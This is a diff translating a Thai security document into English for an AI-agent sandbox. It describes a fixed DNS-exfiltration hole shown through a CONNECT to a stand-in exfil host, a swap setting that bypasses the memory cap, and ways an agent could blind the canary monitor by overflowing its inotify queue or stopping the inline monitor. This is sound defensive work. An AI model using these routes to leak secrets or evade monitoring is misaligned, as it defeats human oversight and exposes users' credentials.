-ที่ต้องรู้ IP ปลายทาง) เคยถูกประเมิน **ก่อน** allowlist squid จึง resolve ทุกชื่อที่ agent ส่งมาใน CONNECT
-แล้วค่อยตอบ 403 — ข้อมูลที่ใส่ไว้ใน label ของชื่อโดเมนจึงไปถึง nameserver ของผู้โจมตีได้ วัดด้วย squid จริง
-+ DNS ปลอมที่บันทึกทุก query:
+**Closed (session 12): DNS exfiltration through the proxy.** The `http_access deny private_dst` rule (a `dst` ACL
+that requires the destination IP) used to be evaluated **before** the allowlist, so Squid resolved every name the agent sent in CONNECT
+before returning 403 — data encoded in the domain labels could therefore reach the attacker's nameserver. Measured using real Squid
++ a fake DNS server that logged every query:
 
 ```
-# ก่อนแก้: CONNECT secret-old.exfil.example.org:443
+# Before the fix: CONNECT secret-old.exfil.example.org:443
 TCP_DENIED/403 CONNECT secret-old.exfil.example.org:443        # squid access.log
-QUERY secret-old.exfil.example.org type 1 from 172.30.0.10     # nameserver ได้ข้อมูลไปแล้ว
-# หลังแก้: 403 เหมือนเดิม แต่ไม่มี query ของชื่อนี้เลย
+QUERY secret-old.exfil.example.org type 1 from 172.30.0.10     # The nameserver has already received the data
+# After the fix: still 403, but there is no query for this name
 ```
 
-ตอนนี้ `deny !allowed_domains` (จับชื่อ ไม่ resolve) มาก่อน `private_dst` ชื่อนอก allowlist จึงไม่ถูก resolve
-เลย ส่วนชื่อใน allowlist ที่ resolve เป็น IP ภายใน (DNS rebinding) ยังถูกปฏิเสธเหมือนเดิม ทดสอบด้วย phase L
-(ค่าที่วัดข้างบนมาจาก squid 6.13 ของ `ubuntu/squid` ใน session คลาวด์ — image จริงใช้ squid 5.7 ของ Debian
-ต้องรัน phase L บน image จริงก่อนออก tag) และ self-test 3b2 วัดว่า resolver ของ Docker (127.0.0.11) ในกรง
-ไม่ตอบชื่อภายนอก (Docker Engine 29.3 บน network `internal`: `SERVFAIL`; บน Docker Desktop ยังไม่ได้วัด)
+Now `deny !allowed_domains` (matches the name without resolving it) comes before `private_dst`, so names outside the allowlist are never resolved.
+Allowlisted names that resolve to private IPs (DNS rebinding) are still refused. This is tested by phase L.
+(The measurements above came from Squid 6.13 in `ubuntu/squid` during a cloud session — the real image uses Debian's Squid 5.7,
+so phase L must run on the real image before a tag is released.) Self-test 3b2 measures that Docker's resolver (127.0.0.11) inside the cage
+does not resolve external names (Docker Engine 29.3 on an `internal` network: `SERVFAIL`; not yet measured on Docker Desktop).
 
-### 4.3 โค้ดที่ agent เขียนแล้วเอาไปรันบนโฮสต์
-กรงคุ้มครองแค่ตอน agent รันอยู่ข้างใน `git diff` ก่อน merge เสมอ
-**บรรเทา:** ตั้ง pre-commit hook สแกน secret และ review diff ทุกครั้ง
+### 4.3 Agent-Written Code Run on the Host
+The cage protects only while the agent is running inside it. Always review `git diff` before merging.
+**Mitigate:** Install a pre-commit secret-scanning hook and review every diff.
 
-### 4.4 Side channel และ resource exhaustion
-`--memory`, `--cpus`, `--pids-limit` จำกัดผลกระทบไว้แล้ว แต่ไม่ได้ป้องกัน
-timing side channel หรือการอ่านข้อมูลข้าม container บนโฮสต์เดียวกัน
+### 4.4 Side Channels and Resource Exhaustion
+`--memory`, `--cpus`, and `--pids-limit` limit impact but do not prevent
+timing side channels or cross-container data access on the same host.
 
-เพดานเหล่านี้ **วัดแล้ว ไม่ใช่อ่านจาก cgroup** (phase M ตั้งแต่ v1.2.9/v1.2.10 — phase A อ่านไฟล์
-`memory.max` / `memory.swap.max` / `pids.max` ซึ่งเป็น label และใต้ gVisor ไฟล์แรกไม่มีอยู่เลย):
+These limits are **measured, not read from cgroups** (phase M since v1.2.9/v1.2.10 — phase A reads
+`memory.max` / `memory.swap.max` / `pids.max`, which are labels, and the first file is absent under gVisor):
 
-| เพดาน | ที่วัดได้ | ตัวที่บังคับจริง |
+| Limit | Measurement | Actual Enforcement |
 |---|---|---|
-| `--memory` | บังคับทุก runtime; เพดาน `256m` ใช้ได้จริง 240 MiB (runc) / 208–224 (gVisor) / 144 (Kata), เพดาน `1024m` ได้ 1008 / 976 / 896 — overhead **คงที่** ไม่ใช่สัดส่วน | cgroup (runc/gVisor) หรือ kernel ของ guest (Kata — `exit=137` แต่ `OOMKilled=false`) |
-| `--memory-swap` | ถ้าตั้งใหญ่กว่า `--memory` **เลี่ยงเพดานได้จริง**: `--memory 256m --memory-swap 512m` จองได้ **496 MiB** บน Docker Desktop (เทียบ 240 MiB เมื่อตั้งเท่ากัน) | การตั้งให้ **เท่ากับ** `--memory` ซึ่ง CLI และชุดทดสอบทำทุกครั้ง |
-| จำนวน process | `--ulimit nproc=64` → fork ได้ 63 แล้ว **EAGAIN** ทุก runtime; `--pids-limit 64` → 63 (`pids.max=64`) **เฉพาะ runc** (gVisor นับ host task, Kata ไม่บังคับใน guest — ดู §4.1) | `--ulimit nproc` เป็นตัวหลัก, `--pids-limit` เป็น backstop บน runc |
+| `--memory` | Enforced under every runtime; cap `256m` allows 240 MiB (runc) / 208–224 (gVisor) / 144 (Kata); cap `1024m` allows 1008 / 976 / 896 — overhead is **constant**, not proportional | cgroup (runc/gVisor) or guest kernel (Kata — `exit=137` but `OOMKilled=false`) |
+| `--memory-swap` | If set above `--memory`, the cap can **actually be bypassed**: `--memory 256m --memory-swap 512m` permits **496 MiB** on Docker Desktop (versus 240 MiB when the values match) | Set it **equal to** `--memory`, as the CLI and test suite do every time |
+| Process count | `--ulimit nproc=64` → 63 forks then **EAGAIN** under every runtime; `--pids-limit 64` → 63 (`pids.max=64`) **only under runc** (gVisor counts host tasks; Kata does not enforce it in the guest — see §4.1) | `--ulimit nproc` is primary; `--pids-limit` is a backstop under runc |
 
-**`RLIMIT_NPROC` เป็นงบของ uid และขอบเขตการนับขึ้นกับโฮสต์ (วัดสองฝั่ง, session 15):** บน runner ของ GitHub
-ซึ่ง **job รันเป็น uid 1001 เอง** เพดาน `nproc=64` ตัวเดียวกันให้ uid 4242 fork ได้ 63 แต่ให้ **uid 1001 fork ได้
-แค่ 4** (run 37764437022) และรอบก่อนหน้านั้น container **สตาร์ต python ไม่ขึ้นเลย** (`exit=255`, fork 0 —
-run 37760397979) เพราะงบถูกใช้หมด ส่วนบน Docker Desktop 100 process ของ uid 1001 ที่ยังมีชีวิตใน container
-อื่น **ไม่ถูกนับ** เข้าเพดานเดียวกัน (fork ได้ 63 แล้ว EAGAIN ตามปกติ) ทิศทางนี้คือ "แน่นกว่าที่ขอ" ไม่ใช่หลวมกว่า
-และเพดานจริงของ CLI คือ `nproc=512` ซึ่งเหลือ headroom พอ — เลข 64 ของ drill เท่านั้นที่ไปชนงบของ uid
-phase M จึงวัด *กลไก* ด้วย uid ที่ไม่มีใครใช้ (4242) และยิง uid 1001 ซ้ำอีกหนึ่งนัดแบบ **note อย่างเดียว**
-เพื่อบันทึกว่าโฮสต์นั้นทำตัวแบบไหน (gVisor/Kata ไม่เจอเรื่องนี้: Sentry และ kernel ของ guest นับแยกในกรง)
+**`RLIMIT_NPROC` is a per-uid budget, and its accounting boundary depends on the host (measured on both platforms, session 15):** on GitHub runners,
+where **the job itself runs as uid 1001**, the same `nproc=64` cap allows uid 4242 to fork 63 processes but lets **uid 1001 fork
+only 4** (run 37764437022); in an earlier run the container **could not start Python at all** (`exit=255`, 0 forks —
+run 37760397979) because the uid's budget was exhausted. On Docker Desktop, 100 live uid 1001 processes in another container
+are **not counted** against the same cap (63 forks, then EAGAIN as expected). This is "stricter than requested," not weaker.
+The CLI's actual limit is `nproc=512`, which has enough headroom — only the drill's cap of 64 hits the uid budget.
+Phase M therefore measures the *mechanism* with an unused uid (4242), then runs a second uid 1001 probe as a **note only**
+to record the host behavior (gVisor/Kata do not have this issue: Sentry and the guest kernel count separately inside the cage).
 
-### 4.5 inotify ใช้ไม่ได้บน bind mount ของ Docker Desktop
+### 4.5 inotify Does Not Work on Docker Desktop Bind Mounts
 
-นี่คือข้อจำกัดที่ต้องอ่านให้จบ เพราะมันกระทบ canary โดยตรง
+Read this limitation in full because it directly affects canaries.
 
-bind mount ของ Docker Desktop บน Windows/macOS ไม่ใช่ filesystem ปกติ
-บน Windows มันคือ 9p/drvfs:
+Docker Desktop bind mounts on Windows/macOS are not normal filesystems.
+On Windows, they use 9p/drvfs:
 
 ```
 /workspace 9p rw,noatime,aname=drvfs;path=D:\;...
 ```
 
-`inotify_add_watch()` บน path นี้ **คืนค่าสำเร็จ** แต่ **ไม่เคยส่ง event ออกมาเลย**
-วัดมาแล้วในการทดสอบจริง: `/workspace/secrets.json` → `NO EVENTS`
-ขณะที่ `/workspace/.secrets/credentials` (named volume บน ext4) และ `/home/ai_user/probe.txt` (overlayfs)
-→ `OPEN|ACCESS(read)` ทั้งคู่
-`noatime` ยังปิดทางเลือกสำรองอย่างการ poll atime ไปด้วย
+`inotify_add_watch()` on this path **returns success** but **never sends an event**.
+Measured in a real test: `/workspace/secrets.json` → `NO EVENTS`,
+while `/workspace/.secrets/credentials` (named volume on ext4) and `/home/ai_user/probe.txt` (overlayfs)
+both produce `OPEN|ACCESS(read)`.
+`noatime` also disables a fallback such as polling atime.
 
-**ผลกระทบ:** canary ที่วางไว้ใน bind mount ตรง ๆ (`/workspace/secrets.json`,
-`/workspace/.env.vault`, `/workspace/.secrets.canary`) **บังคับใช้ไม่ได้บน Docker Desktop**
-บน Linux ที่รัน Docker ตรง ๆ (ext4/xfs/overlayfs) canary เหล่านี้ทำงานครบ
+**Impact:** canaries placed directly in the bind mount (`/workspace/secrets.json`,
+`/workspace/.env.vault`, `/workspace/.secrets.canary`) **cannot be enforced on Docker Desktop**.
+On Linux running Docker natively (ext4/xfs/overlayfs), these canaries work fully.
 
-**สิ่งที่ทำไว้แล้ว:**
+**What is already in place:**
 
-1. **วัด ไม่เดา** — ตอน arm monitor สร้างไฟล์ probe ชั่วคราวในแต่ละไดเรกทอรี
-   อ่านมันเอง แล้วดูว่ามี event มาไหม จากนั้นรายงานตรง ๆ ว่า path ไหน `watchable`
-   path ไหน `DEGRADED` และสรุปเป็น `enforced=N/M`
-   (ใช้ไฟล์ probe ไม่ใช่ canary จริง เพราะการอ่าน canary จะไปทริกเกอร์ monitor
-   ตัวอื่นที่เฝ้าไฟล์เดียวกันอยู่คนละ container)
+1. **Measure; do not guess** — when arming, the monitor creates a temporary probe file in each directory,
+   reads it, and checks for an event. It then reports which paths are `watchable`,
+   which are `DEGRADED`, and the summary as `enforced=N/M`.
+   (It uses a probe file, not a real canary, because reading a canary would trigger another monitor
+   watching the same file from a different container.)
 
-2. **มี canary ที่บังคับใช้ได้จริงในทุกแพลตฟอร์ม** — `/workspace/.secrets` เป็น
-   **named volume** ที่ mount ทับลงไปในโฟลเดอร์โปรเจกต์ อยู่บน ext4 จริงในตัว VM
-   จึงส่ง event ได้ตามปกติ
-   เลือก named volume แทน tmpfs เพราะ tmpfs เป็นของ mount namespace เดียว
-   sentinel ที่อยู่คนละ container จะมองไม่เห็น — named volume ให้ inode ชุดเดียวกัน
-   กับทั้งสอง container และ inotify เฝ้าที่ inode ทั้งสองชั้นจึงเห็นเหตุการณ์เดียวกัน
+2. **A canary that can be enforced on every platform** — `/workspace/.secrets` is a
+   **named volume** mounted over a directory in the project. It uses real ext4 inside the VM,
+   so it delivers events normally.
+   A named volume was chosen instead of tmpfs because tmpfs belongs to one mount namespace
+   and the sentinel in another container cannot see it. A named volume gives both containers
+   the same inodes, so inotify watches on both layers see the same events.
 
-3. **ยังมี canary ใน `$HOME` ของ container** ซึ่งอยู่บน overlayfs และทำงานได้เสมอ
+3. **Canaries also remain in the container's `$HOME`**, which is on overlayfs and always works.
 
-**สิ่งที่ยังเหลือ:** canary ที่วางใน bind mount ตรง ๆ (3 ใน 7 path) ยังบังคับใช้ไม่ได้
-บน Docker Desktop และ monitor จะรายงานตรง ๆ ว่า `enforced=4/7`
-ทั้ง inline monitor และ sentinel เฝ้า vault ได้ทั้งคู่แล้ว บน Linux จะได้ `7/7`
+**Remaining limitation:** canaries placed directly in the bind mount (3 of 7 paths) still cannot be enforced
+on Docker Desktop, and the monitor reports `enforced=4/7` plainly.
+Both the inline monitor and sentinel watch the vault. On Linux, the result is `7/7`.
 
-### 4.6 คิว inotify ล้น = event หาย (ถือเป็น breach)
+### 4.6 inotify Queue Overflow = Lost Events (Treated as a Breach)
 
-inotify ของแต่ละ monitor มีคิวจำกัด (`/proc/sys/fs/inotify/max_queued_events`, ค่าปกติ 16384)
-เมื่อคิวเต็ม kernel **ทิ้ง event ที่ตามมาทั้งหมด** แล้วใส่ `IN_Q_OVERFLOW` ไว้หนึ่งอัน
-agent เขียนไดเรกทอรีที่ถูกเฝ้าได้ (vault และบน Linux คือ root ของ `/workspace`) จึงสร้าง event จำนวนมากได้
+Each monitor's inotify queue is limited (`/proc/sys/fs/inotify/max_queued_events`, default 16384).
+When full, the kernel **drops all subsequent events** and inserts a single `IN_Q_OVERFLOW` event.
+The agent can write to watched directories (the vault and, on Linux, the root of `/workspace`), so it can generate many events.
 
-ก่อน session 12 monitor ข้าม `IN_Q_OVERFLOW` ไปเงียบ ๆ: วัดแล้ว — หยุด monitor ชั่วคราว, สร้างไฟล์
-24000 event ใน vault, อ่าน canary แล้วปล่อย monitor → **ไม่มี breach, monitor ยังบอกว่า armed**
-ตอนนี้ monitor ถือว่าคิวล้นเป็น breach (fail closed) และบอกตรง ๆ ว่ารู้แค่ว่า event หาย:
+Before session 12, the monitor silently ignored `IN_Q_OVERFLOW`: measured by pausing the monitor, creating
+24,000 files in the vault, reading a canary, then resuming the monitor → **no breach; the monitor still reported armed**.
+The monitor now treats queue overflow as a breach (fail closed) and states plainly that it knows only that events were lost:
 
 ```
 *** [SECURITY BREACH] events lost: inotify queue overflowed mode=sentinel
 *** [SECURITY BREACH] Canary events were lost - a canary access cannot be ruled out!
 ```
 
-CLI แสดงผลจาก log ของ sentinel ว่า `its inotify queue overflowed, so events were lost and a canary access
-cannot be ruled out` (ไม่ใช่ "sentinel recorded no breach") ทดสอบด้วย drill E9
+The CLI displays the sentinel log message `its inotify queue overflowed, so events were lost and a canary access
+cannot be ruled out` (not "sentinel recorded no breach"). Tested by drill E9.
 
-**ที่วัดได้จริง:** บนเครื่อง Linux 4 คอร์ (cloud container, overlayfs, session 12) (และเมื่อจำกัดให้ monitor กับผู้โจมตีใช้ 2 คอร์ร่วมกัน) flooder ภาษา C
-2–8 ตัวที่ `--cpus 2` **ไม่ทำให้คิวของ monitor ที่ไม่ถูกหยุดล้น** และ flood 5 วินาทีโดยไม่อ่าน canary ไม่ทำให้
-monitor ใหม่ trip ผิด ๆ agent หยุด inline monitor ได้ (uid เดียวกัน — แต่ก็ฆ่ามันได้อยู่แล้ว) ส่วน sentinel
-ถูกหยุดจาก agent ไม่ได้ บนเครื่องที่ CPU น้อยกว่า (VM ของ Docker Desktop) ยังไม่ได้วัด
-งานที่ไม่ได้มีเจตนาร้ายแทบไม่มีทางสร้าง 16384 event ในไดเรกทอรีเหล่านี้เร็วกว่าที่ monitor อ่านทัน
-แต่ถ้าเกิดขึ้น session จะจบด้วย exit 99 — เราเลือกแบบนี้เพราะ tripwire ที่บอกว่า armed ขณะที่ event หายไป
-แย่กว่าการหยุด session ผิดจังหวะ
+**Measured behavior:** On a 4-core Linux machine (cloud container, overlayfs, session 12), including when the monitor and attacker shared 2 cores, 2–8 C flooders under `--cpus 2` **did not overflow the queue of a monitor that was not paused**; a five-second flood without reading a canary did not falsely trigger the new monitor. The agent can stop the inline monitor (same uid — it could already kill it), but cannot stop the sentinel. This has not been measured on a lower-CPU machine (Docker Desktop VM).
+Benign work is very unlikely to generate 16,384 events in these directories faster than the monitor can process them.
+If it does happen, the session exits with 99 — this was chosen because a tripwire reporting armed while events are lost
+is worse than ending a session unnecessarily.
 
 ---
 
-## 5. Checklist ก่อนใช้งานจริง
+## 5. Pre-Use Checklist
 
-- [ ] `./scripts/setup-host.sh --check` ผ่านทั้งหมด ไม่มี FAIL
-- [ ] `./scripts/verify-isolation.sh` ผ่านครบ 3 เฟส
-- [ ] `.env` เป็น mode 600 และไม่ถูก commit
-- [ ] token ทุกตัวเป็นแบบ fine-grained จำกัด scope แคบที่สุด
-- [ ] ทบทวน `whitelist_domains.txt` แล้ว ไม่มีโดเมนที่ relay traffic ได้
-- [ ] `WARDEN_SENTINEL=1` (ค่าเริ่มต้น)
-- [ ] ใช้ rootless Docker ถ้าสภาพแวดล้อมรองรับ
-- [ ] มีขั้นตอน rotate key ที่พร้อมใช้เมื่อเจอ exit 99
+- [ ] `./scripts/setup-host.sh --check` passes with no FAIL results.
+- [ ] `./scripts/verify-isolation.sh` passes all 3 phases.
+- [ ] `.env` has mode 600 and is not committed.
+- [ ] Every token is fine-grained with the narrowest possible scope.
+- [ ] Review `whitelist_domains.txt`; no domain can relay traffic.
+- [ ] `WARDEN_SENTINEL=1` (default).
+- [ ] Use rootless Docker if the environment supports it.
+- [ ] Have a ready-to-use key rotation procedure for exit 99.
 
 ---
 
-## 6. รายงานช่องโหว่
+## 6. Reporting Vulnerabilities
 
-เจอวิธีหลุดออกจากกรงนี้? เปิด issue ที่
-<https://github.com/mntoyg/AI-Warden/issues> พร้อม reproduction ที่รันซ้ำได้
-กรุณาอย่าใส่ข้อมูลลับจริงลงใน issue
+Found a way out of the cage? Open an issue at
+<https://github.com/mntoyg/AI-Warden/issues> with a reproducible demonstration.
+Please do not include real secrets in the issue.
